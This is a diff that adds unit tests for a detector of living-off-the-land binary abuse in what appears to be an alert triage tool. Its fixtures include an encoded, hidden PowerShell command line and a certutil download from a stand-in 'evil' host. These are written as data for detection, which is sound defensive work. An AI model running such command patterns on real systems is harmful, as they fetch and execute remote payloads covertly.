@@ -10,6 +10,7 @@ from sift.core.checks import (
     check_off_hours, check_new_source_for_user, check_velocity,
     check_allowlisted_ip, check_allowlisted_user, check_allowlisted_hash,
     check_noisy_rule, check_duplicate_flood, check_threat_feed_ip, check_tor_exit,
+    check_lolbin,
 )
 
 
@@ -241,6 +242,37 @@ class TestThreatFeedChecks(unittest.TestCase):
 
     def test_no_feed_hit(self):
         self.assertIsNone(check_threat_feed_ip({"src_ip": "1.2.3.4"}, _ctx()))
+
+
+class TestCheckLolbin(unittest.TestCase):
+
+    def test_lolbin_with_suspicious_arg_triggers(self):
+        alert = {"command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+        self.assertEqual(line["points"], config.WEIGHTS["lolbin"])
+
+    def test_lolbin_without_suspicious_arg_no_signal(self):
+        # Ordinary, benign powershell.exe usage shouldn't trip the signal alone.
+        alert = {"command_line": "powershell.exe -File deploy.ps1"}
+        self.assertIsNone(check_lolbin(alert, _ctx()))
+
+    def test_suspicious_arg_without_lolbin_no_signal(self):
+        alert = {"command_line": "myapp.exe -enc something"}
+        self.assertIsNone(check_lolbin(alert, _ctx()))
+
+    def test_falls_back_to_rule_desc_when_no_command_line(self):
+        alert = {"rule_desc": "certutil.exe -urlcache -f downloadstring http://evil"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+
+    def test_case_insensitive_match(self):
+        alert = {"command_line": "POWERSHELL.EXE -EncodedCommand SQBFAFgA"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+
+    def test_no_command_line_or_rule_desc_no_signal(self):
+        self.assertIsNone(check_lolbin({}, _ctx()))
 
 
 if __name__ == "__main__":
